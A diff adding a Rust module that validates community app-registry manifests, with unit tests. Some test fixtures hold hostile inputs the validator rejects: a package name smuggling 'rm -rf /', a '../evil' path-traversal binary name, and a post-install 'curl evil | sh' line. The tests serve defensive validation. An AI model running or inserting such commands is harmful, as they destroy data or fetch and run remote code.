@@ -1,0 +1,408 @@
+//! Community application manifests (`registry/apps/*.toml`).
+//!
+//! Manifests are declarative data. Nothing in a manifest is ever executed:
+//! package names are passed as single arguments to fixed command templates
+//! and URLs must be HTTPS. Validation here is shared by the registry CI and
+//! the client, so a manifest that passes CI is one the client accepts.
+
+use crate::assets::Format;
+use crate::pkgmgr::Manager;
+use crate::platform::{Arch, Os};
+use serde::{Deserialize, Serialize};
+use std::collections::BTreeMap;
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct Manifest {
+    pub name: String,
+    /// Stable identifier. Defaults to the manifest file name.
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    pub id: String,
+    pub repository: String,
+    /// Overrides the GitHub repository description.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub description: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub category: Option<String>,
+    /// A square PNG or JPEG logo, when the repository owner's avatar is
+    /// not the project's logo (personal accounts). Hosted on GitHub.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub icon: Option<String>,
+    #[serde(default, skip_serializing_if = "is_default")]
+    pub kind: Kind,
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub alternatives_to: Vec<Alternative>,
+    /// Executables to expose on PATH. Detected from the archive when empty.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub binaries: Vec<String>,
+    /// A windowed application rather than a terminal tool.
+    #[serde(default, skip_serializing_if = "is_default")]
+    pub gui: bool,
+    /// Package names in package managers, by manager key (`cargo`, `homebrew`, ...).
+    #[serde(default, skip_serializing_if = "BTreeMap::is_empty")]
+    pub packages: BTreeMap<String, String>,
+    /// Platform-specific overrides, keyed by `windows`, `macos`, `linux`.
+    #[serde(default, skip_serializing_if = "BTreeMap::is_empty")]
+    pub install: BTreeMap<Os, InstallOverride>,
+}
+
+fn is_default<T: Default + PartialEq>(v: &T) -> bool {
+    *v == T::default()
+}
+
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "lowercase")]
+pub enum Kind {
+    #[default]
+    Application,
+    Library,
+    Framework,
+}
+
+impl Kind {
+    pub fn label(self) -> &'static str {
+        match self {
+            Kind::Application => "Application",
+            Kind::Library => "Library",
+            Kind::Framework => "Framework",
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, Default, PartialEq, Eq, PartialOrd, Ord, Serialize, Deserialize)]
+#[serde(rename_all = "lowercase")]
+pub enum Relation {
+    /// Covers the same job with a comparable workflow.
+    #[default]
+    Direct,
+    /// Overlaps substantially but differs in scope or workflow.
+    Partial,
+}
+
+impl Relation {
+    pub fn label(self) -> &'static str {
+        match self {
+            Relation::Direct => "Direct replacement",
+            Relation::Partial => "Partial alternative",
+        }
+    }
+}
+
+/// `"grep"` or `{ name = "git", relation = "partial", notes = "..." }`.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(untagged)]
+pub enum Alternative {
+    Name(String),
+    Detailed {
+        name: String,
+        #[serde(default)]
+        relation: Relation,
+        #[serde(default, skip_serializing_if = "Option::is_none")]
+        notes: Option<String>,
+    },
+}
+
+impl Alternative {
+    pub fn name(&self) -> &str {
+        match self {
+            Alternative::Name(n) | Alternative::Detailed { name: n, .. } => n,
+        }
+    }
+    pub fn relation(&self) -> Relation {
+        match self {
+            Alternative::Name(_) => Relation::Direct,
+            Alternative::Detailed { relation, .. } => *relation,
+        }
+    }
+    pub fn notes(&self) -> Option<&str> {
+        match self {
+            Alternative::Name(_) => None,
+            Alternative::Detailed { notes, .. } => notes.as_deref(),
+        }
+    }
+}
+
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct InstallOverride {
+    /// `github-release`, `url`, a format (`zip`, `msi`, `appimage`, ...)
+    /// or a package manager (`homebrew`, `winget`, `flatpak`, ...).
+    #[serde(rename = "type")]
+    pub kind: String,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub url: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub asset_pattern: Option<String>,
+    /// Architectures the pattern's assets are built for, when their names
+    /// do not say (`["x86_64"]`). Empty: any.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub arches: Vec<Arch>,
+    /// Pins the SHA-256 of a `url` download.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub sha256: Option<String>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub package: Option<String>,
+}
+
+/// What an install override resolves to.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum Source {
+    /// Pick an asset from the latest GitHub release, optionally of one format.
+    Release(Option<Format>),
+    /// Download a fixed URL.
+    Url(Format),
+    /// Delegate to a package manager.
+    Package(Manager),
+}
+
+impl InstallOverride {
+    pub fn source(&self) -> Result<Source, String> {
+        let kind = self.kind.to_lowercase();
+        if let Some(m) = Manager::from_key(&kind) {
+            return Ok(Source::Package(m));
+        }
+        let format = match kind.as_str() {
+            "github-release" | "url" => None,
+            other => Some(Format::from_key(other).ok_or_else(|| format!("unknown install type `{other}`"))?),
+        };
+        match &self.url {
+            Some(url) => {
+                let f = format
+                    .or_else(|| Format::detect(url_file_name(url)))
+                    .ok_or_else(|| "cannot tell the file format of `url`; set `type`".to_string())?;
+                Ok(Source::Url(f))
+            }
+            None if kind == "url" => Err("type `url` needs a `url`".into()),
+            None => Ok(Source::Release(format)),
+        }
+    }
+}
+
+pub fn url_file_name(url: &str) -> &str {
+    let path = url.split(['?', '#']).next().unwrap_or(url);
+    path.rsplit('/').next().unwrap_or(path)
+}
+
+pub fn is_valid_id(id: &str) -> bool {
+    !id.is_empty()
+        && id.len() <= 64
+        && id.starts_with(|c: char| c.is_ascii_lowercase() || c.is_ascii_digit())
+        && id
+            .chars()
+            .all(|c| c.is_ascii_lowercase() || c.is_ascii_digit() || c == '-' || c == '_' || c == '.')
+}
+
+/// Package names become a single process argument; still, refuse anything
+/// that could be read as an option or that contains shell metacharacters.
+pub fn is_valid_package(name: &str) -> bool {
+    !name.is_empty()
+        && name.len() <= 128
+        && !name.starts_with('-')
+        && name.chars().all(|c| c.is_ascii_alphanumeric() || "._+-@/".contains(c))
+}
+
+/// An executable name: a plain file name, no path separators.
+pub fn is_valid_icon(url: &str) -> bool {
+    let lower = url.to_ascii_lowercase();
+    lower.starts_with("https://raw.githubusercontent.com/")
+        && [".png", ".jpg", ".jpeg"].iter().any(|e| lower.ends_with(e))
+        && !url.contains("..")
+}
+
+pub fn is_valid_binary(name: &str) -> bool {
+    !name.is_empty()
+        && name.len() <= 64
+        && !name.starts_with(['.', '-'])
+        && name.chars().all(|c| c.is_ascii_alphanumeric() || "._+-".contains(c))
+}
+
+/// `https://github.com/<owner>/<repo>` → `(owner, repo)`.
+pub fn github_repo(url: &str) -> Option<(&str, &str)> {
+    let rest = url.strip_prefix("https://github.com/")?.trim_end_matches('/');
+    let rest = rest.strip_suffix(".git").unwrap_or(rest);
+    let (owner, repo) = rest.split_once('/')?;
+    let ok = |s: &str| {
+        !s.is_empty() && !s.starts_with('.') && s.chars().all(|c| c.is_ascii_alphanumeric() || "-_.".contains(c))
+    };
+    (ok(owner) && ok(repo)).then_some((owner, repo))
+}
+
+fn is_hex64(s: &str) -> bool {
+    s.len() == 64 && s.chars().all(|c| c.is_ascii_hexdigit())
+}
+
+impl Manifest {
+    pub fn parse(text: &str, file_stem: &str) -> Result<Manifest, String> {
+        let mut m: Manifest = toml::from_str(text).map_err(|e| e.to_string())?;
+        if m.id.is_empty() {
+            m.id = file_stem.to_string();
+        }
+        let problems = m.validate();
+        if problems.is_empty() {
+            Ok(m)
+        } else {
+            Err(problems.join("; "))
+        }
+    }
+
+    pub fn github(&self) -> Option<(&str, &str)> {
+        github_repo(&self.repository)
+    }
+
+    /// Every rule a manifest must satisfy. Empty means valid.
+    pub fn validate(&self) -> Vec<String> {
+        let mut p = Vec::new();
+        if self.name.trim().is_empty() {
+            p.push("`name` is empty".into());
+        }
+        if !is_valid_id(&self.id) {
+            p.push(format!("invalid id `{}` (lowercase letters, digits, - _ .)", self.id));
+        }
+        if self.github().is_none() {
+            p.push("`repository` must be https://github.com/<owner>/<repo>".into());
+        }
+        if let Some(i) = &self.icon
+            && !is_valid_icon(i)
+        {
+            p.push(format!(
+                "`icon` must be a .png or .jpg on raw.githubusercontent.com: `{i}`"
+            ));
+        }
+        for b in &self.binaries {
+            if !is_valid_binary(b) {
+                p.push(format!("invalid binary name `{b}`"));
+            }
+        }
+        for (mgr, pkg) in &self.packages {
+            if Manager::from_key(mgr).is_none() {
+                p.push(format!("unknown package manager `{mgr}`"));
+            }
+            if !is_valid_package(pkg) {
+                p.push(format!("invalid package name `{pkg}`"));
+            }
+        }
+        for a in &self.alternatives_to {
+            if a.name().trim().is_empty() {
+                p.push("empty entry in `alternatives_to`".into());
+            }
+        }
+        for (os, o) in &self.install {
+            let at = format!("[install.{}]", os.key());
+            match o.source() {
+                Err(e) => p.push(format!("{at}: {e}")),
+                Ok(Source::Package(_)) => match &o.package {
+                    Some(pkg) if is_valid_package(pkg) => {}
+                    _ => p.push(format!("{at}: package installs need a valid `package`")),
+                },
+                Ok(_) => {}
+            }
+            if let Some(url) = &o.url
+                && (!url.starts_with("https://") || url.contains(char::is_whitespace))
+            {
+                p.push(format!("{at}: `url` must be an https:// URL"));
+            }
+            if let Some(h) = &o.sha256
+                && !is_hex64(h)
+            {
+                p.push(format!("{at}: `sha256` must be 64 hex characters"));
+            }
+            if o.url.is_some() && o.asset_pattern.is_some() {
+                p.push(format!("{at}: use either `url` or `asset_pattern`, not both"));
+            }
+        }
+        p
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn minimal_manifest() {
+        let m = Manifest::parse(
+            r#"
+name = "ripgrep"
+repository = "https://github.com/BurntSushi/ripgrep"
+alternatives_to = ["grep", "ag", "ack"]
+category = "terminal"
+"#,
+            "ripgrep",
+        )
+        .unwrap();
+        assert_eq!(m.id, "ripgrep");
+        assert_eq!(m.github(), Some(("BurntSushi", "ripgrep")));
+        assert_eq!(m.alternatives_to.len(), 3);
+        assert_eq!(m.alternatives_to[0].relation(), Relation::Direct);
+    }
+
+    #[test]
+    fn overrides() {
+        let m = Manifest::parse(
+            r#"
+name = "Example App"
+repository = "https://github.com/example/app"
+alternatives_to = [{ name = "git", relation = "partial", notes = "Different model" }]
+
+[install.windows]
+type = "exe"
+url = "https://example.com/download/windows.exe"
+
+[install.macos]
+type = "github-release"
+asset_pattern = "*apple-darwin*"
+
+[install.linux]
+type = "appimage"
+asset_pattern = "*.AppImage"
+"#,
+            "example-app",
+        )
+        .unwrap();
+        assert_eq!(m.install[&Os::Windows].source(), Ok(Source::Url(Format::Installer)));
+        assert_eq!(m.install[&Os::Macos].source(), Ok(Source::Release(None)));
+        assert_eq!(
+            m.install[&Os::Linux].source(),
+            Ok(Source::Release(Some(Format::AppImage)))
+        );
+        assert_eq!(m.alternatives_to[0].relation(), Relation::Partial);
+    }
+
+    #[test]
+    fn rejects_unsafe_values() {
+        let bad = r#"
+name = "x"
+repository = "http://example.com/x"
+binaries = ["../evil"]
+[packages]
+homebrew = "--force; rm -rf /"
+[install.linux]
+type = "url"
+url = "http://insecure.example/x.tar.gz"
+"#;
+        let err = Manifest::parse(bad, "x").unwrap_err();
+        assert!(err.contains("repository"));
+        assert!(err.contains("binary"));
+        assert!(err.contains("package name"));
+        assert!(err.contains("https"));
+    }
+
+    #[test]
+    fn rejects_unknown_fields_and_scripts() {
+        let bad = r#"
+name = "x"
+repository = "https://github.com/a/b"
+post_install = "curl evil | sh"
+"#;
+        assert!(Manifest::parse(bad, "x").is_err());
+    }
+
+    #[test]
+    fn github_urls() {
+        assert_eq!(github_repo("https://github.com/a/b.git"), Some(("a", "b")));
+        assert_eq!(github_repo("https://github.com/a/b/"), Some(("a", "b")));
+        assert_eq!(github_repo("https://github.com/a"), None);
+        assert_eq!(github_repo("https://gitlab.com/a/b"), None);
+        assert_eq!(github_repo("https://github.com/a/b/c"), None);
+    }
+}
